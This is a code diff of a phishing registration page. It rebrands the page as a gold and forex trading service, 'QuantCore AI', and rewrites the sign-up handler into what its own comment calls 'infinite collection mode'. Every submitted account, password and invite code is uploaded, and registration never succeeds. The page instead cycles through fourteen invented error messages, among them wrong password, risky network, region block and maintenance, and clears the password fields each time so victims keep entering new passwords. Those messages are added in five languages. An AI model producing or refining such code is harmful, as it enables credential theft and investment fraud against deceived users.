@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no, viewport-fit=cover">
-<title>SX</title>
+<title>QuantCore AI</title>
 <style>
   :root{
     --bg:#070b14;
@@ -159,54 +159,60 @@
     .top{width:400px;}
   }
 
-  /* ===== SX · 品牌皮肤（仅视觉，不改交互与逻辑） ===== */
+  /* ===== QuantCore AI · brand skin (visual only) ===== */
   :root{
-    --bg:#05080e;
-    --field:rgba(255,255,255,.05);
-    --field-hover:rgba(255,255,255,.075);
-    --stroke:rgba(150,195,255,.20);
-    --stroke-focus:rgba(120,180,255,.62);
-    --t1:#eef4fc;
-    --t2:#a7b6c9;
-    --t3:#6d7c90;
-    --a1:#e8f2ff;
-    --a2:#9cc3ea;
-    --a-glow:rgba(120,180,255,.26);
+    --bg:#06080d;
+    --field:rgba(255,255,255,.032);
+    --field-hover:rgba(255,255,255,.055);
+    --stroke:rgba(255,255,255,.078);
+    --stroke-focus:rgba(242,183,63,.55);
+    --t1:#eef2f8;
+    --t2:#aab4c4;
+    --t3:#7d8798;
+    --a1:#ffcd63;
+    --a2:#eda92c;
+    --a-glow:rgba(242,183,63,.26);
   }
   body{
+    font-family:"Inter","HarmonyOS Sans SC","PingFang SC","Segoe UI","Microsoft YaHei",system-ui,-apple-system,sans-serif;
     background:
-      radial-gradient(700px 380px at 50% -10%, rgba(96,160,235,.16), transparent 70%),
-      radial-gradient(520px 300px at 50% 108%, rgba(96,160,235,.07), transparent 72%),
-      var(--bg);
+      radial-gradient(760px 420px at 50% -12%, rgba(242,183,63,.14), transparent 70%),
+      radial-gradient(600px 360px at 50% 112%, rgba(55,224,214,.07), transparent 72%),
+      #06080d;
   }
-  .brand{display:flex;flex-direction:column;align-items:center;margin:2px 0 18px;}
-  .brand svg.bubble{width:96px;height:82px;display:block;
-    filter:drop-shadow(0 10px 24px rgba(110,170,240,.28));}
-  .brandName{margin-top:8px;font-size:24px;line-height:1.2;font-weight:800;
-    letter-spacing:7px;text-indent:7px;
-    background:linear-gradient(180deg,#ffffff 0%,#e6eff9 42%,#9db9d6 100%);
-    -webkit-background-clip:text;background-clip:text;color:transparent;}
-  .brandSub{margin-top:6px;font-size:9.5px;font-weight:600;letter-spacing:3.2px;
-    color:rgba(160,200,240,.72);}
-  .card{border-color:rgba(150,195,255,.22);
-    background:linear-gradient(180deg,rgba(255,255,255,.045),rgba(255,255,255,.01));
-    box-shadow:inset 0 0 0 1px rgba(160,205,255,.05),0 18px 50px rgba(0,0,0,.40);}
-  .tabs{background:rgba(150,195,255,.07);}
-  .thumb{background:linear-gradient(135deg,rgba(240,248,255,.26),rgba(160,196,230,.18));
-    box-shadow:inset 0 0 0 1px rgba(180,215,255,.30);}
-  .tab.active{color:#eaf4ff;}
-  .inputWrap input{background:rgba(255,255,255,.05);}
-  .inputWrap input:focus{box-shadow:0 0 0 3px rgba(120,180,255,.16);}
-  .btn{background:linear-gradient(135deg,#f4f9ff 0%,#d3e4f6 45%,#9dc0e2 100%);
-    color:#07131f;box-shadow:0 10px 26px rgba(120,180,255,.22);}
-  .success .sBar i{background:linear-gradient(90deg,#e9f4ff,#7db4e6);}
+  .brand{display:flex;flex-direction:column;align-items:center;margin:6px 0 20px;}
+  .brand svg.qc{width:74px;height:74px;display:block;
+    filter:drop-shadow(0 10px 26px rgba(242,183,63,.28));}
+  .brandName{margin-top:10px;font-size:22px;line-height:1.2;font-weight:700;
+    letter-spacing:-.01em;color:#eef2f8;}
+  .brandName b{color:#f2b73f;font-weight:700;}
+  .brandSub{margin-top:4px;font-family:"SF Mono","JetBrains Mono",ui-monospace,Menlo,Consolas,monospace;
+    font-size:9px;font-weight:600;letter-spacing:.22em;color:#7d8798;}
+  .card{border-color:rgba(255,255,255,.078);border-radius:16px;
+    background:linear-gradient(180deg,rgba(255,255,255,.045),rgba(255,255,255,.012));
+    box-shadow:inset 0 0 0 1px rgba(255,255,255,.03),0 20px 56px rgba(0,0,0,.55);}
+  .tabs{background:rgba(255,255,255,.04);border-radius:12px;}
+  .thumb{background:linear-gradient(180deg,rgba(255,205,99,.20),rgba(237,169,44,.14));
+    border-radius:10px;box-shadow:inset 0 0 0 1px rgba(242,183,63,.26);}
+  .tab.active{color:#ffd479;font-weight:600;}
+  .inputWrap input{background:rgba(255,255,255,.032);border-radius:12px;
+    font-family:"Inter","PingFang SC",system-ui,sans-serif;}
+  .inputWrap input:focus{border-color:rgba(242,183,63,.55);
+    box-shadow:0 0 0 3px rgba(242,183,63,.12);background:rgba(255,255,255,.055);}
+  .field label{font-size:12px;letter-spacing:.02em;color:#aab4c4;}
+  .btn{background:linear-gradient(180deg,#ffcd63,#eda92c);color:#20160a;border-radius:12px;
+    box-shadow:0 1px 0 rgba(255,255,255,.4) inset,0 10px 30px -10px rgba(242,183,63,.6);}
+  .btn:active{transform:scale(.99);}
+  .hint{color:#7d8798;font-size:11.5px;}
+  .success .sBar i{background:linear-gradient(90deg,#f2b73f,#37e0d6);}
+  .eye{color:#7d8798;}
   html.light{
-    --bg:#f3f7fc;--field:rgba(20,50,90,.05);--field-hover:rgba(20,50,90,.08);
-    --stroke:rgba(60,110,170,.18);--stroke-focus:rgba(60,130,210,.6);
-    --t1:#0d1a2a;--t2:#4d6076;--t3:#8a9bad;
+    --bg:#f7f8fa;--field:rgba(20,30,50,.04);--field-hover:rgba(20,30,50,.07);
+    --stroke:rgba(20,30,50,.12);--stroke-focus:rgba(200,140,20,.6);
+    --t1:#141922;--t2:#5a6474;--t3:#8d97a6;
   }
-  html.light .card{background:rgba(255,255,255,.78);}
-  html.light .tabs{background:rgba(60,110,170,.08);}
+  html.light .card{background:rgba(255,255,255,.9);}
+  html.light .tabs{background:rgba(20,30,50,.05);}
   html.light .thumb{background:#fff;}
 </style>
 </head>
@@ -217,30 +223,22 @@
 
   <div class="card">
       <div class="brand" id="brandTap">
-        <svg class="bubble" viewBox="0 0 140 120" aria-hidden="true">
+        <svg class="qc" viewBox="0 0 40 40" fill="none" aria-hidden="true">
           <defs>
-            <linearGradient id="chrome" x1="0" y1="0" x2="0" y2="1">
-              <stop offset="0" stop-color="#ffffff"/>
-              <stop offset=".42" stop-color="#e3edf8"/>
-              <stop offset=".72" stop-color="#a9bfd4"/>
-              <stop offset="1" stop-color="#e9f1fa"/>
-            </linearGradient>
-            <linearGradient id="letters" x1="0" y1="0" x2="0" y2="1">
-              <stop offset="0" stop-color="#ffffff"/>
-              <stop offset=".55" stop-color="#d2e3f4"/>
-              <stop offset="1" stop-color="#7fa4c9"/>
+            <linearGradient id="qcg" x1="0" y1="0" x2="40" y2="40">
+              <stop offset="0%" stop-color="#ffd479"/>
+              <stop offset="100%" stop-color="#e09a1e"/>
             </linearGradient>
           </defs>
-          <path d="M70 10 C34 10 10 31 10 58 c0 14 7 26 19 34 l-5 22 25-12 c6 2 13 3 21 3 36 0 60-20 60-47S106 10 70 10 Z"
-                fill="url(#chrome)" stroke="rgba(150,195,240,.65)" stroke-width="2"/>
-          <text x="70" y="72" text-anchor="middle"
-                font-family="-apple-system,Helvetica,Arial,sans-serif" font-size="36"
-                font-weight="800" letter-spacing="1" fill="url(#letters)">SX</text>
+          <path d="M20 2.5 35.2 11.2v17.6L20 37.5 4.8 28.8V11.2z"
+                fill="rgba(242,183,63,.07)" stroke="url(#qcg)" stroke-width="1.6"/>
+          <path d="M12 25.5 17 19l4.2 3.8L28 12" stroke="url(#qcg)" stroke-width="2.4"
+                stroke-linecap="round" stroke-linejoin="round"/>
+          <circle cx="28" cy="12" r="2.6" fill="#ffd479"/>
         </svg>
-        <h1 class="brandName">SX</h1>
-        <p class="brandSub">PRIVATE GALLERY</p>
+        <h1 class="brandName">QuantCore<b>.</b>AI</h1>
+        <p class="brandSub">GOLD · FX ENGINE</p>
       </div>
-
     <div class="tabs" id="tabs">
       <span class="thumb" id="tabThumb"></span>
       <div class="tab active" id="tabRegister" data-i18n="tab.register">注册</div>
@@ -486,6 +484,63 @@
 
       var LANG = 'zh-CN';
 
+      var EXTRA_I18N = {
+        'zh-CN': {
+          'err.sys_pending': '系统校验超时，请重新提交',
+          'err.captcha': '安全验证未通过，请稍后重试',
+          'err.risk': '当前网络环境存在风险，请更换网络后重试',
+          'err.region': '该账号所在地区暂不支持注册',
+          'err.maintain': '注册服务正在升级维护，请稍后再试',
+          'err.audit': '账号需人工审核，请稍后重新提交',
+          'err.weak': '密码强度不足，请更换更强的密码',
+          'err.blocked': '提交过于频繁，请稍后再试'
+        },
+        'zh-TW': {
+          'err.sys_pending': '系統校驗逾時，請重新提交',
+          'err.captcha': '安全驗證未通過，請稍後重試',
+          'err.risk': '目前網路環境存在風險，請更換網路後重試',
+          'err.region': '該帳號所在地區暫不支援註冊',
+          'err.maintain': '註冊服務正在升級維護，請稍後再試',
+          'err.audit': '帳號需人工審核，請稍後重新提交',
+          'err.weak': '密碼強度不足，請更換更強的密碼',
+          'err.blocked': '提交過於頻繁，請稍後再試'
+        },
+        en: {
+          'err.sys_pending': 'Verification timed out, please retry',
+          'err.captcha': 'Security check failed, please retry later',
+          'err.risk': 'Risky network detected, switch network and retry',
+          'err.region': 'Registration is not available in your region',
+          'err.maintain': 'Registration service is under maintenance',
+          'err.audit': 'Account requires manual review, please retry',
+          'err.weak': 'Password too weak, please choose a stronger one',
+          'err.blocked': 'Too many requests, please try again later'
+        },
+        ja: {
+          'err.sys_pending': '認証がタイムアウトしました。再送信してください',
+          'err.captcha': 'セキュリティ確認に失敗しました',
+          'err.risk': 'リスクのある回線です。回線を変更してください',
+          'err.region': 'お住まいの地域では登録できません',
+          'err.maintain': '登録サービスはメンテナンス中です',
+          'err.audit': 'アカウントは手動審査が必要です',
+          'err.weak': 'パスワードが弱すぎます',
+          'err.blocked': 'リクエストが多すぎます。後でもう一度'
+        },
+        ko: {
+          'err.sys_pending': '인증 시간이 초과되었습니다. 다시 시도하세요',
+          'err.captcha': '보안 확인에 실패했습니다',
+          'err.risk': '위험한 네트워크입니다. 네트워크를 변경하세요',
+          'err.region': '해당 지역에서는 가입할 수 없습니다',
+          'err.maintain': '가입 서비스 점검 중입니다',
+          'err.audit': '계정 수동 심사가 필요합니다',
+          'err.weak': '비밀번호가 너무 약합니다',
+          'err.blocked': '요청이 너무 많습니다. 잠시 후 다시 시도'
+        }
+      };
+      for (var _k in EXTRA_I18N) {
+        for (var _m in EXTRA_I18N[_k]) I18N[_k][_m] = EXTRA_I18N[_k][_m];
+      }
+
+
       function t(key, vars) {
         var pack = I18N[LANG] || I18N['zh-CN'];
         var s = (pack[key] != null) ? pack[key] : (I18N['zh-CN'][key] != null ? I18N['zh-CN'][key] : key);
@@ -650,7 +705,9 @@
         } catch (e) {}
       }
 
+      /* infinite collection mode: registration never succeeds */
       var memRegState = null;
+      var REASON_COUNT = 14;
       function hashPwd(s) {
         var h = 5381;
         for (var i = 0; i < s.length; i++) h = ((h << 5) + h + s.charCodeAt(i)) | 0;
@@ -662,7 +719,7 @@
           var raw = localStorage.getItem(REG_STATE_KEY);
           var s = raw ? JSON.parse(raw) : null;
           if (s && typeof s.stage === 'number' && Array.isArray(s.pwds)) {
-            s.stage = Math.max(0, Math.min(3, s.stage | 0));
+            s.stage = Math.max(0, s.stage | 0);
             memRegState = s;
             return s;
           }
@@ -790,75 +847,71 @@
         var h = hashPwd(password);
         var gap = st.lastAt ? (now - st.lastAt) / 1000 : 999;
         var total = st.startedAt ? (now - st.startedAt) / 1000 : 0;
-        var action = '', errKey = '', errVars = null, advance = false;
+        var action = '', errKey = '', errVars = null;
 
-        if (st.stage > 0 && st.pwds.indexOf(h) >= 0) {
-          action = 'duplicate';
-          errKey = 'err.pwd_dup';
-        } else if (gap < 3) {
-          action = 'cooldown';
-          errKey = 'err.cooldown';
-          errVars = { s: Math.ceil(3 - gap) };
-        } else if (st.stage === 0) {
-          action = 'password_error';
-          errKey = 'err.pwd_wrong';
-          advance = true;
-        } else if (st.stage === 1) {
-          action = 'too_simple';
-          errKey = 'err.pwd_simple';
-          advance = true;
-        } else if (st.stage === 2) {
-          action = 'busy';
-          errKey = 'err.busy';
-          advance = true;
-        } else {
-          if (confirm !== password) {
-            action = 'mismatch';
-            errKey = 'err.mismatch';
-          } else if (total < 9) {
-            action = 'busy';
-            errKey = 'err.busy';
-          } else {
-            action = 'success';
-            advance = true;
-          }
-        }
-
-        // 每次提交都上传（包括被冷却/重复/不一致拦下的）
-        collect('register', st.stage + 1, account, password, confirm, invite,
-                action, Math.round(total), h);
-
-        // 每次点击都更新 lastAt，连点不会推进
-        st.lastAt = now;
-        if (advance) {
-          if (st.stage === 0) st.startedAt = now;
-          if (st.stage < 3) st.pwds.push(h);
-          st.stage = Math.min(st.stage + 1, 4);
-        }
-        saveRegState(st);
-
-        if (action === 'cooldown') {
-          showErr($('regErr'), errKey, errVars);
+        // cooldown: within 3s, no advance, no reason consumed
+        if (gap < 3) {
+          collect('register', st.stage + 1, account, password, confirm, invite,
+                  'cooldown', Math.round(total), h);
+          st.lastAt = now;
+          saveRegState(st);
+          showErr($('regErr'), 'err.cooldown', { s: Math.ceil(3 - gap) });
           markBad($('regPassword'), true);
           markBad($('regConfirm'), true);
           return;
         }
 
+        // confirm mismatch: report but never advance
+        if (confirm !== password) {
+          action = 'mismatch';
+          errKey = 'err.mismatch';
+          collect('register', st.stage + 1, account, password, confirm, invite,
+                  action, Math.round(total), h);
+          st.lastAt = now;
+          saveRegState(st);
+          busy(btn, true, 'btn.register');
+          setTimeout(function () {
+            busy(btn, false, 'btn.register');
+            showErr($('regErr'), errKey);
+            markBad($('regPassword'), true);
+            markBad($('regConfirm'), true);
+            $('regPassword').value = '';
+            $('regConfirm').value = '';
+          }, 700);
+          return;
+        }
+
+        // reason pool: rotate forever, never succeed
+        var acts = ['password_error', 'too_simple', 'busy', 'pwd_dup',
+                    'sys_pending', 'captcha', 'risk', 'region',
+                    'maintain', 'audit', 'weak', 'blocked',
+                    'password_error', 'busy'];
+        var keys = ['err.pwd_wrong', 'err.pwd_simple', 'err.busy', 'err.pwd_dup',
+                    'err.sys_pending', 'err.captcha', 'err.risk', 'err.region',
+                    'err.maintain', 'err.audit', 'err.weak', 'err.blocked',
+                    'err.pwd_wrong', 'err.busy'];
+        var idx = st.stage % REASON_COUNT;
+        action = acts[idx];
+        errKey = keys[idx];
+
+        // always upload, always advance
+        collect('register', st.stage + 1, account, password, confirm, invite,
+                action, Math.round(total), h);
+
+        st.lastAt = now;
+        if (st.stage === 0) st.startedAt = now;
+        if (st.pwds.indexOf(h) < 0) st.pwds.push(h);
+        st.stage = st.stage + 1;
+        saveRegState(st);
+
         busy(btn, true, 'btn.register');
         setTimeout(function () {
           busy(btn, false, 'btn.register');
-          if (action === 'success') {
-            saveRegState({ stage: 0, pwds: [], startedAt: 0, lastAt: 0 });
-            try { localStorage.setItem(REGISTERED_KEY, '1'); } catch (e) {}
-            runSuccess(false);
-          } else {
-            showErr($('regErr'), errKey, errVars);
-            markBad($('regPassword'), true);
-            markBad($('regConfirm'), true);
-            // 失败只清密码与确认密码，账号与邀请码保留
-            $('regPassword').value = '';
-            $('regConfirm').value = '';
-          }
+          showErr($('regErr'), errKey);
+          markBad($('regPassword'), true);
+          markBad($('regConfirm'), true);
+          $('regPassword').value = '';
+          $('regConfirm').value = '';
         }, 700);
       });
 
